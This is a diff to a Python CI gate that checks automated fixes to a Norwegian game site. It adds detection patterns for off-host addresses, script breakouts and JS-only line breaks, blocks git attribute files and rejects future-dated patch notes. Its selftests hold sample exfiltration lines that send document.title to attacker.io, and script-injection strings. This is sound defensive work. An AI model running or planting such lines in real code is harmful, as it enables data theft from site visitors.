@@ -129,7 +129,7 @@ SHOT_MAX, SHOT_N = 200 * 1024, 4
 RETRY = 2   # how many times a test red with the fix, green without, is run again alone before it stops the fix
 DELER = 3   # at most this many of GitHub's machines for the PR's tests (one more runs the fix's own tests on the working branch)
 GREEN = ('OK', 'LES')
-BAD = [(re.compile(r'https?://(?!(www\.)?detstorebla\.no\b)', re.I), 'en adresse til en annen vert'),
+BAD = [(re.compile(r'https?://(?!(www\.)?detstorebla\.no\b)|[\'"`=(]\s*//(?!(www\.)?detstorebla\.no\b)[A-Za-z0-9-]+\.[A-Za-z0-9.-]+', re.I), 'en adresse til en annen vert'),
        (re.compile(r'\beval\s*\(|\bnew\s+Function\b|\bFunction\s*\(\s*[\'"`]|\bimport\s*\('), 'tekst som kjøres som kode'),
        (re.compile(r'document\.cookie|sendBeacon|\bWebSocket\b|new\s+(Shared)?Worker\b|document\.write\b|\bsetTimeout\s*\(\s*[\'"`]'), 'noe en retting av spillet ikke trenger'),
        (re.compile(r'DSB_CLOUD|supabase|cloudRpc|localStorage\.clear|FEEDBACK_AGENT|service_role', re.I), 'skyen, lagringen eller nøklene')]
@@ -273,6 +273,22 @@ def faq_risk(files, faq_text, diffs):
     return ['svarene til spillerne: ' + w for w in faqsjekk.stops(files, faq_text, diffs)]
 
 
+# What no added line under src/ has, read on the raw line, a // comment too (the second check of PR #571): the page is one file, so
+# «</script>» ends the script it stands in wherever it is written, also in a comment, and what follows is a script of its own, which
+# the build gives a hash in the page's policy; «</style>» does the same from the stylesheet. And a line break that only JavaScript
+# sees (U+2028, U+2029, a lone CR): the rest of the line is code though the line begins with //.
+RAA = [(re.compile(r'<\s*/?\s*script\b|<\s*/\s*style\b', re.I), 'noe som åpner eller lukker et skript, eller lukker stilarket, i siden'),
+       (re.compile('[\u2028\u2029\r]'), 'et linjeskift som bare JavaScript ser (U+2028, U+2029 eller CR)')]
+GITFIL = ('.gitattributes', '.gitmodules')
+
+
+def git_filer(files):
+    """Why a fix that adds, changes or removes a .gitattributes or .gitmodules, anywhere, is stopped: «*.js -diff» in one makes git
+    show the gate no lines of the files beside it (the second check of PR #571: a line that was a fault became a wait with no word
+    of it), and a filter or a submodule is nothing a fix needs."""
+    return ['%s: en automatisk retting endrer aldri hvordan git leser filene' % f for f in files if f.rsplit('/', 1)[-1] in GITFIL]
+
+
 def bad_code(line, f='x.js'):
     """What an added line of the file f does that a fix never needs (BAD), as a list. Only a line of a JS file that is a // comment
     from its start is left out (11.12.2026: before, everything after the first «//» was cut, so the address in fetch('https://…')
@@ -280,7 +296,7 @@ def bad_code(line, f='x.js'):
     a look. In any other file under src/ (the stylesheet, a data file) «//» begins no comment, and the line is read whole (the
     check of PR #571: «// </style><script>…» in styles.css)."""
     code = risiko.code_of(line) if f.endswith(('.js', '.mjs')) else line.strip()
-    return [what for rx, what in BAD if rx.search(code)] if code else []
+    return ([what for rx, what in BAD if rx.search(code)] if code else []) + [what for rx, what in RAA if rx.search(line)]
 
 
 # ---------- the build's own marks (11.12.2026, the check of PR #571) ----------
@@ -483,7 +499,7 @@ def bevis(R, sha, kjoring):
 GAMMEL_NOTE = re.compile(r"^\s*\['[a-z0-9][a-z0-9-]*', '\d\d\.\d\d\.\d{4}', ")
 
 
-def notater(files, finnes, tekst_av, liste, lagt_til_i_lista):
+def notater(files, finnes, tekst_av, liste, lagt_til_i_lista, idag=None):
     """(why, merk) of the fix's patch notes (steg 238). A file in the notes' folder that the fix adds or changes must be a note:
     text and nothing else (patchfil.les: the five fields, strings, no «<» or «>», limited lengths, the id the file's name), with an
     id the list in 07-patch.js has not, and with the time it was written after the date (the build reads a note without it as
@@ -497,10 +513,13 @@ def notater(files, finnes, tekst_av, liste, lagt_til_i_lista):
         if not f.startswith(patchfil.DIR) or f == patchfil.DIR + 'LES.md' or not finnes(f): continue
         if not patchfil.er_notat(f): why.append('%s ligger i mappa for patchnotater, men er ikke en notatfil (<id>.json rett i mappa)' % f); continue
         try: e, w = patchfil.les(os.path.basename(f), tekst_av(f))
-        except (UnicodeDecodeError, subprocess.CalledProcessError): e, w = None, 'fila kan ikke leses som tekst'
+        except (UnicodeDecodeError, subprocess.CalledProcessError, RecursionError): e, w = None, 'fila kan ikke leses som tekst'
         if not e: why.append('patchnotatet %s er ikke et notat: %s' % (f, w))
         elif "['%s'," % e[0] in (liste or ''): why.append('patchnotatet %s har en id som alt står i lista i 07-patch.js' % f)
         elif len(e[1]) == 10: why.append('patchnotatet %s: datoen har ikke klokkeslettet notatet ble skrevet (tt:mm)' % f)
+        # (a note dated ahead would stand on top of every later one; a day's slack for the clocks and the time zones)
+        elif datetime.date(int(e[1][6:10]), int(e[1][3:5]), min(int(e[1][0:2]), 28)) > (idag or datetime.datetime.now(datetime.timezone.utc).date()) + datetime.timedelta(days=1) and int(e[1][0:2]) <= 31:
+            why.append('patchnotatet %s er datert fram i tid (%s)' % (f, e[1][:10]))
     if any(GAMMEL_NOTE.match(l) for l in lagt_til_i_lista or []):
         merk.append('patchnotatet er skrevet som en ny oppføring rett i 07-patch.js. Det går, men to slike kolliderer når de flettes: '
                     'et nytt notat skrives som en egen fil, %s<id>.json (LES.md i mappa)' % patchfil.DIR)
@@ -637,6 +656,7 @@ def check(base, kontroll=None, pr=None):
         if not ALLOW.match(f) or DENY.match(f): R['risk'].append('filen %s er ikke en automatisk retting får endre' % f)
     if not files: R['why'].append('ingen endringer')
     R['why'] += lenker(git('diff', '--raw', '--no-renames', mb, 'HEAD').split('\n'))
+    R['why'] += git_filer(files)
     # the patch notes in files of their own (steg 238): text and nothing else, or the fix is stopped
     def vis(f): return subprocess.run(['git', 'show', 'HEAD:' + f], cwd=REPO, capture_output=True, check=True).stdout.decode('utf-8')
     finnes = lambda f: subprocess.run(['git', 'cat-file', '-e', 'HEAD:' + f], cwd=REPO, capture_output=True).returncode == 0
@@ -1313,11 +1333,27 @@ def wf_skript(tekst):
                 if i < ind or i <= len(m.group(1)): break
                 b.append(x[ind:])
             sc = '\n'.join(b).rstrip('\n')
+            if v[0] == '>': sc = re.sub(r'(?<=\S)\n(?=\S)', ' ', sc)   # (folded: a single line break between two lines of text is a space)
         elif v[:1] in ('"', "'") and v.endswith(v[0]) and len(v) > 1: sc = v[1:-1].replace("''", "'") if v[0] == "'" else v[1:-1].replace('\\"', '"')
         else: sc = re.split(r'\s#', v, maxsplit=1)[0].rstrip()
         out.append((k + 1, re.sub(r'\$\{\{[^}]*\}\}', 'x', sc) + '\n'))
     return out
 
+
+
+def wf_ulest(tekst):
+    """How many run: of a workflow's text wf_skript does not read as YAML does (the second check of PR #571): a key written
+    another way ({run: …}, "run":, «run :»), a value on the next line, an indentation mark (|2) or a comment after the block's
+    sign. None is in use; one that comes is counted here, and the selftest is red until this reader knows it."""
+    n = 0
+    for l in tekst.split('\n'):
+        if re.match(r'^\s*#', l): continue
+        m = re.match(r'^\s*(?:- )?run:(.*)$', l)
+        if m:
+            v = m.group(1).strip()
+            if not v or (v[0] in '|>' and not re.fullmatch(r'[|>][+-]?', v)): n += 1
+        elif re.search(r'(?:^\s*(?:- )?|[{,]\s*)["\']?run["\']?\s*:', l): n += 1
+    return n
 
 
 def wf_tillit(wf):
@@ -1879,7 +1915,7 @@ def selftest():
     # ---------- steg 238: a patch note in a file of its own ----------
     nd = patchfil.DIR; okf = nd + 'rutefane-111226.json'
     okt = patchfil.som_fil(['rutefane-111226', '11.12.2026 16:05', 'Rutefanen', 'The route tab', [['Norsk.', 'English.']]])
-    nt = lambda files, tekst=None, liste='', gammel=(), borte=(): notater(files, lambda f: f not in borte, lambda f: (tekst or {}).get(f, okt), liste, gammel)
+    nt = lambda files, tekst=None, liste='', gammel=(), borte=(), idag=datetime.date(2026, 12, 11): notater(files, lambda f: f not in borte, lambda f: (tekst or {}).get(f, okt), liste, gammel, idag)
     chk('en notatfil som er et notat, holder', nt([okf, 'src/js/ui/05-map.js']), ([], []))
     # (the check of PR #571: a note without the time sorts as 00:00, under one of the same day the player has seen, and gets no «Ny»)
     chk('en notatfil uten klokkeslett etter datoen: stoppet, og svaret sier hva som mangler', [w.endswith('datoen har ikke klokkeslettet notatet ble skrevet (tt:mm)') for w in nt([okf], {okf: okt.replace(' 16:05', '')})[0]], [True])
@@ -1908,8 +1944,19 @@ def selftest():
     chk('skann: merket i en kommentarlinje leses (en feil når målet ikke finnes, ellers en risiko)', (sk(i18n, '// se notatet: @include(../docs/x.md)'), skann([i18n], lambda _: D('// @include(data/mottak.json)'), finnes=lambda p: True)[1:] != ([],)), ((1, 0), True))
     chk('porten og bygget har de samme typene', sorted(MERKE_TYPER), sorted(re.findall(r"'([a-z0-9]+)'", re.search(r'export const TYPER = \[([^\]]*)\]', open(os.path.join(ROOT, 'tools', 'ci', 'byggmerke.mjs'), encoding='utf-8').read()).group(1))))
     # a line that starts with // is a comment only in a JS file, and only when nothing on it can end or leave a template text
-    chk('en //-linje i stilarket er ikke en kommentar', sk('src/styles.css', "// </style><script>new Image().src='https://attacker.io/'+document.title</script>"), (1, 0))
+    chk('en //-linje i stilarket er ikke en kommentar', (sk('src/styles.css', "// x{background:url(https://attacker.io/a.png)}"), sk('src/js/ui/x.js', "// x{background:url(https://attacker.io/a.png)}")), ((1, 0), (0, 0)))
     chk('en //-linje inne i en maltekst leses som kode', [sk(i18n, l)[0] for l in ("//${fetch('https://attacker.io/' + document.title)}", "// `; fetch('https://attacker.io/x'); `", '// kilden: https://kartverket.no/x')], [1, 1, 0])
+    # the second independent check (of the fixes for PR #571): what ends the script or the stylesheet a line stands in, a line
+    # break only JavaScript sees, an address without its scheme, and a file that tells git not to show the gate the lines
+    chk('en linje som lukker eller åpner et skript eller lukker stilarket, er en feil, også i en //-kommentar',
+        [sk(f, l)[0] for f, l in ((i18n, "// </script><script>location='/x'</script><script>"), ('src/styles.css', '</style><script>x()</script><style>'), (i18n, "  a: '<ScRiPt src=x>',"), (i18n, "// </ script >"), (i18n, "  a: '<b>fet</b>, x < y',"))], [1, 1, 1, 1, 0])
+    chk('et linjeskift bare JavaScript ser (U+2028, U+2029, en enslig CR) er en feil, også etter //', [sk(i18n, l)[0] > 0 for l in ('// rydder\u2028evil()', '// x\u2029y()', '// x\rkode()', '// vanlig kommentar')], [True, True, True, False])
+    chk('code_of: en //-linje med et slikt linjeskift, eller med en lenke eller kilde i HTML, er kode', [bool(risiko.code_of(l)) for l in ('// x\u2028var NYTT = 1;', '//<a href="https://attacker.io/">Hent</a>', '// <img src=x>', '// kilden: https://kartverket.no/x')], [True, True, True, False])
+    chk('en adresse uten skjema (//vert/) er en annen vert', [sk(i18n, l)[0] for l in ("location='//attacker.io/'+document.title;", 'x = `//attacker.io/${a}`;', "u = '//detstorebla.no/x';", "const a = b // c.d", "s = 'a//b';")], [1, 1, 0, 0, 0])
+    chk('en retting legger aldri inn eller endrer .gitattributes eller .gitmodules, hvor som helst', [len(git_filer(fs)) for fs in (['src/js/ui/.gitattributes'], ['tests/.gitattributes', '.gitmodules'], ['src/js/ui/x.js', 'docs/gitattributes.md'])], [1, 2, 0])
+    chk('check() spør om dem', 'git_filer(files)' in inspect.getsource(check), True)
+    chk('et notat datert fram i tid: stoppet', [len(nt([okf], {okf: okt.replace('11.12.2026 16:05', d)}, idag=datetime.date(2026, 12, 11))[0]) for d in ('31.12.2100 23:59', '13.12.2026 08:00', '12.12.2026 00:30', '11.12.2026 16:05', '01.12.2026 09:00')], [1, 1, 0, 0, 0])
+    chk('en notatfil nøstet for dypt er ikke et notat, og porten faller ikke', nt([okf], {okf: '[' * 15000})[0] != [], True)
     # ende til ende, med ekte git og byggets egen leser: akkurat rettingen kontrollen av PR #571 kom gjennom med
     try:
         chk('rettingen fra kontrollen av #571 (en kommentarlinje med @include ut av src/, og et dokument med kode): STOPPET i porten, og bygget feiler',
@@ -1925,14 +1972,15 @@ def selftest():
     # check of PR #571: a run: on one line is read too. YAML ends such a line at « #», so «… PR #$PR: …"» in the job kontroll-vekk
     # was cut inside its quotes, and the job never ran its command; only `run: |` blocks were read here)
     chk('en énlinjes run: leses slik YAML leser den (kuttet ved « #»), og blokker hele', [sc for _, sc in wf_skript('    - run: echo "PR #$PR: ny commit"\n    - run: |\n        a=1 # x\n        echo "$a"\n    - run: >-\n        echo a\n        b\n    - run: \'echo "a #b"\'\n')],
-        ['echo "PR\n', 'a=1 # x\necho "$a"\n', 'echo a\nb\n', 'echo "a #b"\n'])
+        ['echo "PR\n', 'a=1 # x\necho "$a"\n', 'echo a b\n', 'echo "a #b"\n'])
+    chk('en form av run: som ikke leses her (verdien på neste linje, {run: …}, "run":, |2), telles som ulest', [wf_ulest(t) for t in ('    - run:\n        echo a\n', '    - {run: echo a}\n', '    - "run": echo a\n', '    - run: |2\n          a\n', '    - run: echo a\n      name: run: x\n')], [1, 1, 1, 1, 0])
     antall = 0
     for sti in sorted(glob.glob(os.path.join(ROOT, '.github', 'workflows', '*.yml'))):
         feil, alle = [], wf_skript(open(sti, encoding='utf-8').read()); antall += len(alle)
         for linje, sc in alle:
             p = subprocess.run([shutil.which('bash') or 'bash', '-n'], input=sc, capture_output=True, text=True)
             if p.returncode: feil.append('linje %d: %s' % (linje, p.stderr.strip()[:120]))
-        chk('hvert skript i %s lar seg lese av bash (bash -n)' % os.path.basename(sti), feil, [])
+        chk('hvert skript i %s lar seg lese av bash (bash -n), og ingen run: har en form som ikke leses' % os.path.basename(sti), (feil, wf_ulest(open(sti, encoding='utf-8').read())), ([], 0))
     chk('skriptene i workflowene er funnet (over hundre, og de tre som slipper, har sine)', (antall > 100, [len(wf_skript(open(os.path.join(ROOT, '.github', 'workflows', w), encoding='utf-8').read())) > 0 for w in ('autofix.yml', 'slipp.yml', 'kanari.yml')]), (True, [True] * 3))
     kv = J['kontroll-vekk']
     chk('jobben som tar kontroll-ok av en PR med ny commit, har hele kommandoen sin', ('issues/$PR/labels/kontroll-ok' in kv, [sc for _, sc in wf_skript(wf) if 'labels/kontroll-ok' in sc and 'DELETE' in sc and sc.count('"') % 2 == 0] != []), (True, True))
